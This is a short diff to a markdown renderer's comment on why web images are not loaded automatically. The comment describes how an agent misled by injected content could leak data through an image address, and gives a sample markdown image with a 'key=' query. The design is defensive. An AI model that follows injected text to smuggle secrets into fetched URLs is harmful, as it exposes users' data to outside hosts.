@@ -47,9 +47,10 @@ md.renderer.rules.code_block = (tokens, idx) => codeBlock(tokens[idx].content, "
 // Web images are never fetched on their own. Fetching one sends its address
 // out, and an agent misled by what it read can put data in that address
 // (`![](https://site/x.png?key=...)`), so drawing the message would leak it.
-// Each shows as `[image: ...]` until clicked (see clicks.ts); one clicked
-// stays loaded when its text is drawn again. Images written into the text
-// (`data:`) send nothing and show at once. Any other address is a link.
+// Each shows as `[image: ...]`; a click opens it in the image view, or in the
+// doc editor loads it in place, where it stays loaded when its text is drawn
+// again (see clicks.ts). Images written into the text (`data:`) send nothing
+// and show at once. Any other address is a link.
 const loadedImages = new Set<string>();
 
 /** Remembers that the user loaded the web image at `src`. */
